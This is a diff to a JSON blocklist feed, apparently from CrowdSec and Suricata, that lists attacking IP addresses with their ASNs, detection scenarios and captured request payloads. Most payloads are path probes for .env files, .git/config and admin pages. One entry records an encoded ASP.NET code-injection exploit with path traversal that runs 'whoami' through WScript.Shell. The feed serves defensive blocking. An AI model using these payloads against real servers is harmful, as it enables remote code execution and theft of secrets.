@@ -1,52 +1,13 @@
 {
-  "generated_at": "2026-12-11T01:00:00Z",
+  "generated_at": "2026-12-11T13:00:00Z",
   "ttl_days": 7,
   "scope": "crowdsec",
   "counts": {
-    "total": 45,
-    "v4": 45,
+    "total": 49,
+    "v4": 49,
     "v6": 0
   },
   "items": [
-    {
-      "ip": "95.111.216.250",
-      "family": "v4",
-      "first_seen": "2026-12-04T09:00:00Z",
-      "last_seen": "2026-12-04T09:00:00Z",
-      "scenarios": [
-        "crowdsec/http-technology-probing"
-      ],
-      "sources": [
-        "crowdsec"
-      ],
-      "asn": "202053",
-      "asn_name": "UPCLOUD UpCloud Ltd",
-      "asn_prefix": "95.111.216.0/21",
-      "payloads": [
-        "GET /remote/login"
-      ]
-    },
-    {
-      "ip": "172.172.162.167",
-      "family": "v4",
-      "first_seen": "2026-12-04T08:00:00Z",
-      "last_seen": "2026-12-04T08:00:00Z",
-      "scenarios": [
-        "crowdsec/http-technology-probing"
-      ],
-      "sources": [
-        "crowdsec"
-      ],
-      "asn": "8075",
-      "asn_name": "MICROSOFT-CORP-MSN-AS-BLOCK - Microsoft Corporation",
-      "asn_prefix": "172.160.0.0/11",
-      "tags": [
-        "mwl:cloud=\"azure\""
-      ],
-      "payloads": [
-        "GET /owa/auth/logon.aspx"
-      ]
-    },
     {
       "ip": "74.82.47.4",
       "family": "v4",
@@ -1131,6 +1092,168 @@
       "payloads": [
         "GET /debug/pprof/",
         "GET /metrics"
+      ]
+    },
+    {
+      "ip": "174.138.73.244",
+      "family": "v4",
+      "first_seen": "2026-12-11T10:00:00Z",
+      "last_seen": "2026-12-11T10:00:00Z",
+      "scenarios": [
+        "crowdsec/http-dos-swithcing-ua",
+        "crowdsec/http-probing"
+      ],
+      "sources": [
+        "crowdsec"
+      ],
+      "asn": "14061",
+      "asn_name": "DIGITALOCEAN-ASN - DigitalOcean",
+      "asn_prefix": "174.138.64.0/20",
+      "payloads": [
+        "HEAD /de/",
+        "HEAD /cms/",
+        "HEAD /en/",
+        "HEAD /blog2/",
+        "HEAD /portal/",
+        "HEAD /site1/",
+        "HEAD /v2/",
+        "HEAD /shop/",
+        "HEAD /old/",
+        "HEAD /wp/",
+        "HEAD /press/",
+        "HEAD /us/"
+      ]
+    },
+    {
+      "ip": "146.190.233.48",
+      "family": "v4",
+      "first_seen": "2026-12-11T08:00:00Z",
+      "last_seen": "2026-12-11T08:00:00Z",
+      "scenarios": [
+        "crowdsec/http-path-traversal-probing",
+        "suricata/ET WEB_SERVER Possible SQL Injection (exec) in HTTP URI"
+      ],
+      "sources": [
+        "crowdsec",
+        "suricata"
+      ],
+      "asn": "14061",
+      "asn_name": "DIGITALOCEAN-ASN - DigitalOcean",
+      "asn_prefix": "146.190.224.0/20",
+      "payloads": [
+        "GET /(X(A))/QYlGEB:%E2%80%9D,1)%E2%80%A8%23If%20P=0%E2%80%A8End%20Sub%E2%80%A8Shared%20Sub%20New%E2%80%A8Dim%20r=HttpContext.Current.Response%E2%80%A8r.Headers(%E2%80%9CX-Marker%E2%80%9D)=%E2%80%9CPWNED-%E2%80%9D&Split(CreateObject(%E2%80%9CWScript.Shell%E2%80%9D).Exec(%E2%80%9Cwhoami%E2%80%9D).StdOut.ReadAll.Trim,vbLf)(0)%E2%80%A8r.End%E2%80%A8End%20Sub%E2%80%A8Sub%20R(__ctrl)%E2%80%A8%23Const%20P=1%E2%80%A8%23EndIf%E2%80%A8'/.../.../.../.../.../.../.../Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f\u2026",
+        "GET /(X(A))/rKUbzd:%E2%80%9D,1)%E2%80%A8%23If%20P=0%E2%80%A8End%20Sub%E2%80%A8Shared%20Sub%20New%E2%80%A8Dim%20r=HttpContext.Current.Response%E2%80%A8r.Headers(%E2%80%9CX-Marker%E2%80%9D)=%E2%80%9CPWNED-%E2%80%9D&Split(CreateObject(%E2%80%9CWScript.Shell%E2%80%9D).Exec(%E2%80%9Cwhoami%E2%80%9D).StdOut.ReadAll.Trim,vbLf)(0)%E2%80%A8r.End%E2%80%A8End%20Sub%E2%80%A8Sub%20R(__ctrl)%E2%80%A8%23Const%20P=1%E2%80%A8%23EndIf%E2%80%A8'/.../.../.../.../.../.../.../.../Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f\u2026",
+        "GET /(X(A))/twOhJW:%E2%80%9D,1)%E2%80%A8%23If%20P=0%E2%80%A8End%20Sub%E2%80%A8Shared%20Sub%20New%E2%80%A8Dim%20r=HttpContext.Current.Response%E2%80%A8r.Headers(%E2%80%9CX-Marker%E2%80%9D)=%E2%80%9CPWNED-%E2%80%9D&Split(CreateObject(%E2%80%9CWScript.Shell%E2%80%9D).Exec(%E2%80%9Cwhoami%E2%80%9D).StdOut.ReadAll.Trim,vbLf)(0)%E2%80%A8r.End%E2%80%A8End%20Sub%E2%80%A8Sub%20R(__ctrl)%E2%80%A8%23Const%20P=1%E2%80%A8%23EndIf%E2%80%A8'/.../.../.../.../.../.../.../Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f\u2026",
+        "GET /(X(A))/rYNinT:%E2%80%9D,1)%E2%80%A8%23If%20P=0%E2%80%A8End%20Sub%E2%80%A8Shared%20Sub%20New%E2%80%A8Dim%20r=HttpContext.Current.Response%E2%80%A8r.Headers(%E2%80%9CX-Marker%E2%80%9D)=%E2%80%9CPWNED-%E2%80%9D&Split(CreateObject(%E2%80%9CWScript.Shell%E2%80%9D).Exec(%E2%80%9Cwhoami%E2%80%9D).StdOut.ReadAll.Trim,vbLf)(0)%E2%80%A8r.End%E2%80%A8End%20Sub%E2%80%A8Sub%20R(__ctrl)%E2%80%A8%23Const%20P=1%E2%80%A8%23EndIf%E2%80%A8'/.../.../.../.../.../.../.../Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11\u2026",
+        "GET /(X(A))/xyQQeG:%E2%80%9D,1)%E2%80%A8%23If%20P=0%E2%80%A8End%20Sub%E2%80%A8Shared%20Sub%20New%E2%80%A8Dim%20r=HttpContext.Current.Response%E2%80%A8r.Headers(%E2%80%9CX-Marker%E2%80%9D)=%E2%80%9CPWNED-%E2%80%9D&Split(CreateObject(%E2%80%9CWScript.Shell%E2%80%9D).Exec(%E2%80%9Cwhoami%E2%80%9D).StdOut.ReadAll.Trim,vbLf)(0)%E2%80%A8r.End%E2%80%A8End%20Sub%E2%80%A8Sub%20R(__ctrl)%E2%80%A8%23Const%20P=1%E2%80%A8%23EndIf%E2%80%A8'/.../.../.../.../.../.../.../.../Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f\u2026",
+        "GET /(X(A))/cIGlsT:%E2%80%9D,1)%E2%80%A8%23If%20P=0%E2%80%A8End%20Sub%E2%80%A8Shared%20Sub%20New%E2%80%A8Dim%20r=HttpContext.Current.Response%E2%80%A8r.Headers(%E2%80%9CX-Marker%E2%80%9D)=%E2%80%9CPWNED-%E2%80%9D&Split(CreateObject(%E2%80%9CWScript.Shell%E2%80%9D).Exec(%E2%80%9Cwhoami%E2%80%9D).StdOut.ReadAll.Trim,vbLf)(0)%E2%80%A8r.End%E2%80%A8End%20Sub%E2%80%A8Sub%20R(__ctrl)%E2%80%A8%23Const%20P=1%E2%80%A8%23EndIf%E2%80%A8'/.../.../.../.../.../.../.../.../Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f\u2026",
+        "GET /(X(A))/gUrdyF:%E2%80%9D,1)%E2%80%A8%23If%20P=0%E2%80%A8End%20Sub%E2%80%A8Shared%20Sub%20New%E2%80%A8Dim%20r=HttpContext.Current.Response%E2%80%A8r.Headers(%E2%80%9CX-Marker%E2%80%9D)=%E2%80%9CPWNED-%E2%80%9D&Split(CreateObject(%E2%80%9CWScript.Shell%E2%80%9D).Exec(%E2%80%9Cwhoami%E2%80%9D).StdOut.ReadAll.Trim,vbLf)(0)%E2%80%A8r.End%E2%80%A8End%20Sub%E2%80%A8Sub%20R(__ctrl)%E2%80%A8%23Const%20P=1%E2%80%A8%23EndIf%E2%80%A8'/.../.../.../.../.../.../.../Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f\u2026"
+      ]
+    },
+    {
+      "ip": "66.132.159.16",
+      "family": "v4",
+      "first_seen": "2026-12-11T06:00:00Z",
+      "last_seen": "2026-12-11T06:00:00Z",
+      "scenarios": [
+        "crowdsec/http-bad-user-agent"
+      ],
+      "sources": [
+        "crowdsec"
+      ],
+      "asn": "398324",
+      "asn_name": "CENSYS-ARIN-01 - Censys, Inc.",
+      "asn_prefix": "66.132.159.0/24",
+      "tags": [
+        "mwl:scanner=\"censys\""
+      ],
+      "payloads": [
+        "GET /",
+        "GET /debug/pprof/"
+      ]
+    },
+    {
+      "ip": "54.204.143.190",
+      "family": "v4",
+      "first_seen": "2026-12-11T06:00:00Z",
+      "last_seen": "2026-12-11T06:00:00Z",
+      "scenarios": [
+        "crowdsec/http-admin-interface-probing",
+        "crowdsec/http-probing",
+        "crowdsec/http-sensitive-files",
+        "crowdsec/http-technology-probing"
+      ],
+      "sources": [
+        "crowdsec"
+      ],
+      "asn": "14618",
+      "asn_prefix": "54.204.0.0/15",
+      "tags": [
+        "mwl:cloud=\"aws\""
+      ],
+      "payloads": [
+        "GET /info.php",
+        "GET /admin/.env",
+        "GET /administrator/.env",
+        "GET /phpinfo.php",
+        "GET /",
+        "GET /.git/config",
+        "GET /.env",
+        "GET /.env.local",
+        "GET /.env.production",
+        "GET /.env.staging",
+        "GET /.env.development",
+        "GET /.env.test",
+        "GET /.env.remote",
+        "GET /.env.bak",
+        "GET /.env.backup"
+      ]
+    },
+    {
+      "ip": "66.132.172.194",
+      "family": "v4",
+      "first_seen": "2026-12-11T03:00:00Z",
+      "last_seen": "2026-12-11T03:00:00Z",
+      "scenarios": [
+        "crowdsec/http-bad-user-agent"
+      ],
+      "sources": [
+        "crowdsec"
+      ],
+      "asn": "398324",
+      "asn_name": "CENSYS-ARIN-01 - Censys, Inc.",
+      "asn_prefix": "66.132.172.0/24",
+      "payloads": [
+        "GET /"
+      ]
+    },
+    {
+      "ip": "165.227.94.183",
+      "family": "v4",
+      "first_seen": "2026-12-11T02:00:00Z",
+      "last_seen": "2026-12-11T02:00:00Z",
+      "scenarios": [
+        "crowdsec/http-dos-swithcing-ua",
+        "crowdsec/http-probing"
+      ],
+      "sources": [
+        "crowdsec"
+      ],
+      "asn": "14061",
+      "asn_name": "DIGITALOCEAN-ASN - DigitalOcean",
+      "asn_prefix": "165.227.80.0/20",
+      "payloads": [
+        "HEAD /shop/",
+        "HEAD /new/",
+        "HEAD /",
+        "HEAD /portal/",
+        "HEAD /us/",
+        "HEAD /website/",
+        "HEAD /wp/",
+        "HEAD /store/",
+        "HEAD /old/",
+        "HEAD /fr/",
+        "HEAD /site1/"
       ]
     }
   ]
